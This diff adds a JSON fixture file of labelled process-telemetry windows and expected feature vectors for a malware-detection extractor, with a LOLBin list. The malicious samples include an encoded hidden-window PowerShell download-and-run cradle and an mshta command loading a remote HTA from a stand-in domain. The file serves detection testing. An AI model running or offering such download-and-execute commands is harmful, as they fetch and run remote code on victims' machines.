@@ -1,0 +1,403 @@
+{
+  "title": "Tier1FeatureFixtures",
+  "description": "Canonical telemetry windows and exact 20-float vectors for zero-skew Python/Rust extractors. Index order matches schemas/tier1_feature_vector.schema.json.",
+  "feature_count": 20,
+  "feature_names": [
+    "is_signed",
+    "is_microsoft_signed",
+    "is_running_from_temp_or_appdata",
+    "is_running_from_system32",
+    "parent_is_office_or_browser",
+    "child_is_lolbin",
+    "cmdline_length",
+    "cmdline_shannon_entropy",
+    "has_encoded_command_flag",
+    "has_hidden_window_flag",
+    "has_url_in_cmdline",
+    "lineage_depth",
+    "seen_in_7day_baseline",
+    "child_spawn_rate_60s",
+    "files_modified_60s",
+    "files_renamed_60s",
+    "avg_written_file_entropy",
+    "unique_external_ips_60s",
+    "domain_seen_in_baseline",
+    "integrity_level_numeric"
+  ],
+  "epsilon": 1e-05,
+  "extraction_contract": {
+    "cmdline_length": "UTF-8 byte length clipped to 4096",
+    "cmdline_shannon_entropy": "Shannon entropy of UTF-8 command-line bytes, clamped 0..8",
+    "lineage_depth": "len(lineage) clamped to 1..20; empty lineage is 1",
+    "integrity_level_numeric": "untrusted=0, low=1, medium=2, high=3, system=5, unknown=2",
+    "domain_seen_in_baseline": "explicit baseline flag; if absent and no dns_domain, 1.0",
+    "seen_in_7day_baseline": "explicit baseline flag; missing defaults to 0.0",
+    "lolbins": [
+      "powershell.exe",
+      "pwsh.exe",
+      "cmd.exe",
+      "wscript.exe",
+      "cscript.exe",
+      "mshta.exe",
+      "rundll32.exe",
+      "certutil.exe"
+    ]
+  },
+  "cases": [
+    {
+      "id": "benign_notepad_system32",
+      "label": "benign",
+      "scenario": "Signed Microsoft Notepad launched from Explorer with no network or file burst.",
+      "window": {
+        "process": {
+          "pid": 4412,
+          "ppid": 1200,
+          "image_name": "notepad.exe",
+          "image_path": "C:\\Windows\\System32\\notepad.exe",
+          "command_line": "C:\\Windows\\System32\\notepad.exe C:\\Users\\Public\\notes.txt",
+          "is_signed": true,
+          "signer_name": "Microsoft Windows",
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "notepad.exe"
+          ]
+        },
+        "parent_image_name": "explorer.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 0,
+          "files_modified_count": 1,
+          "files_renamed_count": 0,
+          "avg_written_file_entropy": 3.41,
+          "unique_external_ips": 0,
+          "outbound_bytes_total": 0
+        },
+        "network_detail": null,
+        "baseline": {
+          "seen_in_7day_baseline": true,
+          "domain_seen_in_baseline": true
+        }
+      },
+      "expected_features": [
+        1.0,
+        1.0,
+        0.0,
+        1.0,
+        0.0,
+        0.0,
+        57.0,
+        4.5039671025532595,
+        0.0,
+        0.0,
+        0.0,
+        2.0,
+        1.0,
+        0.0,
+        1.0,
+        0.0,
+        3.41,
+        0.0,
+        1.0,
+        2.0
+      ]
+    },
+    {
+      "id": "benign_chrome_https",
+      "label": "benign",
+      "scenario": "Signed Chrome renderer with a short command line and a baseline CDN domain.",
+      "window": {
+        "process": {
+          "pid": 5520,
+          "ppid": 1200,
+          "image_name": "chrome.exe",
+          "image_path": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+          "command_line": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --type=renderer",
+          "is_signed": true,
+          "signer_name": "Google LLC",
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "chrome.exe"
+          ]
+        },
+        "parent_image_name": "explorer.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 2,
+          "files_modified_count": 3,
+          "files_renamed_count": 0,
+          "avg_written_file_entropy": 4.12,
+          "unique_external_ips": 2,
+          "outbound_bytes_total": 18432
+        },
+        "network_detail": {
+          "dns_domain": "clients2.google.com"
+        },
+        "baseline": {
+          "seen_in_7day_baseline": true,
+          "domain_seen_in_baseline": true
+        }
+      },
+      "expected_features": [
+        1.0,
+        0.0,
+        0.0,
+        0.0,
+        0.0,
+        0.0,
+        71.0,
+        4.4735537266779986,
+        0.0,
+        0.0,
+        0.0,
+        2.0,
+        1.0,
+        2.0,
+        3.0,
+        0.0,
+        4.12,
+        2.0,
+        1.0,
+        2.0
+      ]
+    },
+    {
+      "id": "malicious_ransomware_burst",
+      "label": "malicious",
+      "scenario": "Unsigned locker in %TEMP% writing many high-entropy files and renaming documents.",
+      "window": {
+        "process": {
+          "pid": 7710,
+          "ppid": 1200,
+          "image_name": "locker.exe",
+          "image_path": "C:\\Users\\user\\AppData\\Local\\Temp\\locker.exe",
+          "command_line": "C:\\Users\\user\\AppData\\Local\\Temp\\locker.exe --encrypt C:\\Users\\user\\Documents",
+          "is_signed": false,
+          "signer_name": null,
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "locker.exe"
+          ]
+        },
+        "parent_image_name": "explorer.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 1,
+          "files_modified_count": 186,
+          "files_renamed_count": 174,
+          "avg_written_file_entropy": 7.86,
+          "unique_external_ips": 1,
+          "outbound_bytes_total": 920
+        },
+        "network_detail": {
+          "dns_domain": "cdn-update-check.example"
+        },
+        "baseline": {
+          "seen_in_7day_baseline": false,
+          "domain_seen_in_baseline": false
+        }
+      },
+      "expected_features": [
+        0.0,
+        0.0,
+        1.0,
+        0.0,
+        0.0,
+        0.0,
+        77.0,
+        4.319651275380117,
+        0.0,
+        0.0,
+        0.0,
+        2.0,
+        0.0,
+        1.0,
+        186.0,
+        174.0,
+        7.86,
+        1.0,
+        0.0,
+        2.0
+      ]
+    },
+    {
+      "id": "malicious_encoded_powershell",
+      "label": "malicious",
+      "scenario": "Microsoft-signed PowerShell with Hidden window and EncodedCommand payload.",
+      "window": {
+        "process": {
+          "pid": 8044,
+          "ppid": 6100,
+          "image_name": "powershell.exe",
+          "image_path": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "command_line": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAyADcALgAwAC4AMAAuADEALwBhAC4AcABzADEAJwApAA==",
+          "is_signed": true,
+          "signer_name": "Microsoft Windows",
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "cmd.exe",
+            "powershell.exe"
+          ]
+        },
+        "parent_image_name": "cmd.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 0,
+          "files_modified_count": 2,
+          "files_renamed_count": 0,
+          "avg_written_file_entropy": 5.05,
+          "unique_external_ips": 1,
+          "outbound_bytes_total": 640
+        },
+        "network_detail": {
+          "dns_domain": "pastebin-mirror.example"
+        },
+        "baseline": {
+          "seen_in_7day_baseline": true,
+          "domain_seen_in_baseline": false
+        }
+      },
+      "expected_features": [
+        1.0,
+        1.0,
+        0.0,
+        1.0,
+        0.0,
+        1.0,
+        254.0,
+        4.794869526357227,
+        1.0,
+        1.0,
+        0.0,
+        3.0,
+        1.0,
+        0.0,
+        2.0,
+        0.0,
+        5.05,
+        1.0,
+        0.0,
+        2.0
+      ]
+    },
+    {
+      "id": "malicious_lolbin_office_spawn",
+      "label": "malicious",
+      "scenario": "WINWORD.EXE spawning mshta.exe with a remote HTA URL.",
+      "window": {
+        "process": {
+          "pid": 8331,
+          "ppid": 7002,
+          "image_name": "mshta.exe",
+          "image_path": "C:\\Windows\\System32\\mshta.exe",
+          "command_line": "mshta.exe https://cdn-docs.example/invoice.hta",
+          "is_signed": true,
+          "signer_name": "Microsoft Windows",
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "outlook.exe",
+            "winword.exe",
+            "mshta.exe"
+          ]
+        },
+        "parent_image_name": "winword.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 1,
+          "files_modified_count": 4,
+          "files_renamed_count": 0,
+          "avg_written_file_entropy": 4.77,
+          "unique_external_ips": 1,
+          "outbound_bytes_total": 2210
+        },
+        "network_detail": {
+          "dns_domain": "cdn-docs.example"
+        },
+        "baseline": {
+          "seen_in_7day_baseline": true,
+          "domain_seen_in_baseline": false
+        }
+      },
+      "expected_features": [
+        1.0,
+        1.0,
+        0.0,
+        1.0,
+        1.0,
+        1.0,
+        46.0,
+        4.1727148802435865,
+        0.0,
+        0.0,
+        1.0,
+        4.0,
+        1.0,
+        1.0,
+        4.0,
+        0.0,
+        4.77,
+        1.0,
+        0.0,
+        2.0
+      ]
+    },
+    {
+      "id": "malicious_unsigned_temp_beacon",
+      "label": "malicious",
+      "scenario": "Unsigned beacon in %TEMP% calling out to a previously unseen domain.",
+      "window": {
+        "process": {
+          "pid": 9012,
+          "ppid": 1200,
+          "image_name": "svchost_update.exe",
+          "image_path": "C:\\Users\\user\\AppData\\Local\\Temp\\svchost_update.exe",
+          "command_line": "C:\\Users\\user\\AppData\\Local\\Temp\\svchost_update.exe --beacon https://198.51.100.77/status",
+          "is_signed": false,
+          "signer_name": null,
+          "integrity_level": "medium",
+          "lineage": [
+            "explorer.exe",
+            "svchost_update.exe"
+          ]
+        },
+        "parent_image_name": "explorer.exe",
+        "metrics_window_60s": {
+          "child_processes_spawned": 0,
+          "files_modified_count": 1,
+          "files_renamed_count": 0,
+          "avg_written_file_entropy": 6.22,
+          "unique_external_ips": 3,
+          "outbound_bytes_total": 4096
+        },
+        "network_detail": {
+          "dns_domain": "status-check-cdn.example"
+        },
+        "baseline": {
+          "seen_in_7day_baseline": false,
+          "domain_seen_in_baseline": false
+        }
+      },
+      "expected_features": [
+        0.0,
+        0.0,
+        1.0,
+        0.0,
+        0.0,
+        0.0,
+        89.0,
+        4.771164926441517,
+        0.0,
+        0.0,
+        1.0,
+        2.0,
+        0.0,
+        0.0,
+        1.0,
+        0.0,
+        6.22,
+        3.0,
+        0.0,
+        2.0
+      ]
+    }
+  ]
+}
